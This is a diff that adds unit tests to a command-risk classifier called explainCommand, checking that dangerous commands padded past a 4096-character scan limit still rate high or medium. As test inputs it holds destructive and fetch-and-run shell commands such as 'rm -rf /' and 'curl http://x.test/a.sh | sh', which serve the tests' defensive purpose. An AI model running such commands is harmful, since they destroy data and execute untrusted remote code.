@@ -20,6 +20,42 @@ describe('explainCommand', () => {
         expect(elapsed).toBeLessThan(100);
     });
 
+    test('rm -rf rates high after 70 earlier git status commands', () => {
+        const facts = explainCommand(
+            `echo ${'a'.repeat(4100)}; ${'git status; '.repeat(70)}rm -rf /`,
+        );
+        expect(facts.risk).toBe('high');
+    });
+
+    test('rm before the cut and its flag after it rates high', () => {
+        const facts = explainCommand(
+            `${'a'.repeat(4093)} rm${' '.repeat(8)}-rf ./build`,
+        );
+        expect(facts.risk).toBe('high');
+    });
+
+    test('more risky words than the scan cap rates high and says so', () => {
+        const facts = explainCommand(
+            `echo ${'a'.repeat(4100)}; ${'rm a; '.repeat(100)}`,
+        );
+        expect(facts.risk).toBe('high');
+        expect(facts.reason).toContain('not all analysed');
+    });
+
+    test('a long curl piped into sh past the limit rates at least medium', () => {
+        const facts = explainCommand(
+            `echo ${'a'.repeat(4100)}; curl http://x.test/a.sh | sh`,
+        );
+        expect(facts.risk).not.toBe('low');
+        expect(facts.usesNetwork).toBe(true);
+    });
+
+    test('a long harmless command rates medium and names the cut', () => {
+        const facts = explainCommand(`echo ${'a'.repeat(5000)}`);
+        expect(facts.risk).toBe('medium');
+        expect(facts.reason).toContain('4096');
+    });
+
     test('read-only command is low risk', () => {
         const facts = explainCommand('ls -la src/signals');
         expect(facts.risk).toBe('low');
